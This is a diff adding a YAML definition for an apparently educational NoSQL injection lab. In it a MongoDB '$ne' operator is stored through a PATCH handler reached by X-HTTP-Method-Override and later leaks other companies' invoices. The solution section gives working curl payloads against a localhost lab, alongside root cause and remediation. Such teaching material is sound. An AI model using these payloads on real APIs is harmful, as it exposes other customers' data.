@@ -1,0 +1,82 @@
+# REST-05: Invoices by company name. Lab data for the NoSQLi Range academy.
+id: REST-05
+order: 27
+title: Invoices by company name
+category: rest-api
+technique: second-order
+api: rest
+api_entry: http://127.0.0.1:8680/api/v2 (OpenAPI document /api/v2/openapi.json)
+difficulty: Intermediate
+engine: mongodb
+engine_version: MongoDB 8.0.38
+cwe:
+  primary: CWE-943
+  related: [CWE-20]
+summary: A legacy PATCH handler, reached through a method override, stores a billing company as sent; the invoices query uses it later.
+scenario: >-
+  Business customers keep a billing profile. GET /api/v2/me/invoices lists every invoice billed to the profile's
+  company, so colleagues share them. PUT checks the profile; the API edge refuses PATCH, but the OpenAPI document
+  says clients may send POST with X-HTTP-Method-Override. Your company is Blake & Moss Studio.
+objective: Make the invoices API list invoices billed to other companies.
+application:
+  feature: Billing profile and company invoices (app API v2)
+  route: POST /api/v2/me/billing-profile with X-HTTP-Method-Override PATCH, then GET /api/v2/me/invoices
+  vulnerable_parameter: company (JSON body of the PATCH, stored)
+  other_parameters: [vatId, invoiceEmail]
+  query_context: The stored company is the filter value of a later query (second-order)
+  start: /developers
+query:
+  vulnerable: |-
+    // stored: billing_profiles { company: { $ne: "Blake & Moss Studio" } }
+    db.invoices.find({ company: { $ne: "Blake & Moss Studio" } }).sort({ issuedAt: -1 }).limit(50)
+  secure: |-
+    db.invoices.find({ company: { $eq: "Blake & Moss Studio" } }).sort({ issuedAt: -1 }).limit(50)
+learning_objectives:
+  - Reach a handler the API edge blocks by using an HTTP method override.
+  - Follow a stored value into a later query (second-order injection).
+prerequisites:
+  - SEC-01 or SEC-02 helps.
+accounts:
+  - {username: jordan.blake@example.net, password: Jordan-Shops-2026, role: Customer, billing to Blake & Moss Studio (you)}
+completion:
+  rule: target_documents_returned
+  condition: The invoices API returned invoices billed to other companies.
+  evidence: The shop reports the ids of the invoices it returned; the validator compares them with other companies' invoices.
+reset:
+  procedure: Rebuilds nm2_lab_rest05 (billing profiles and invoices included). Your progress is kept.
+  scope: [mongodb]
+secure_implementation:
+  reference: services/shop/src/features/api.js (region NM2:REST-05 secure, patchProfile and invoices)
+  summary: PATCH checks its values like PUT, and the invoices query compares the stored company as a string with $eq.
+code:
+  region: NM2:REST-05
+  vulnerable: services/shop/src/vulnerable/rest05-billing-override.js
+  secure: services/shop/src/features/api.js
+source_to_sink:
+  - "Source: company in the JSON body of POST /api/v2/me/billing-profile with X-HTTP-Method-Override: PATCH."
+  - "Store: billing_profiles.updateOne({ userId }, { $set: { company } }) keeps the object as sent."
+  - "Sink, later: db.invoices.find({ company: profile.company }) in GET /api/v2/me/invoices."
+  - "Observed: the invoices in the JSON response."
+root_cause: One handler of the same resource skips validation, and the stored value is trusted when it is read back into a query.
+remediation:
+  - Validate every handler of a resource the same way, including legacy and override-only ones.
+  - Treat stored values as untrusted in queries; compare with $eq and check their type when reading.
+hints:
+  - Try PATCH /api/v2/me/billing-profile. What does the error say clients should do?
+  - Does the PATCH handler check types like PUT does?
+  - The stored company is used later, as it is, by /api/v2/me/invoices.
+solution:
+  walkthrough:
+    - text: 'Sign in as Jordan Blake in the browser where you launched the lab and copy the Cookie header of any NexaMart2 request into $C (nexamart2_lab, nexamart2_build, nexamart2_sid). A plain PATCH is refused at the edge (405):'
+      code: |-
+        curl -s -X PATCH -H "Cookie: $C" -H 'Content-Type: application/json' -d '{"company": "x"}' http://127.0.0.1:8680/api/v2/me/billing-profile
+    - text: 'Send it as POST with the override header. The old PATCH handler stores the object as sent:'
+      code: |-
+        curl -s -H "Cookie: $C" -H 'Content-Type: application/json' -H 'X-HTTP-Method-Override: PATCH' \
+          -d '{"company": {"$ne": "Blake & Moss Studio"}}' http://127.0.0.1:8680/api/v2/me/billing-profile
+    - text: 'Now list the invoices of "your company":'
+      code: |-
+        curl -s -H "Cookie: $C" http://127.0.0.1:8680/api/v2/me/invoices
+    - text: Invoices of other companies come back and the lab is solved. In the secure build the PATCH gets 400.
+database_notes: 'MongoDB 5.0 and later store field names that start with $ inside documents, so { $ne: … } survives the update and acts as an operator when read back into a filter.'
+regression_test: tests/e2e/test_labs.py::test_exploit[REST-05-vulnerable]
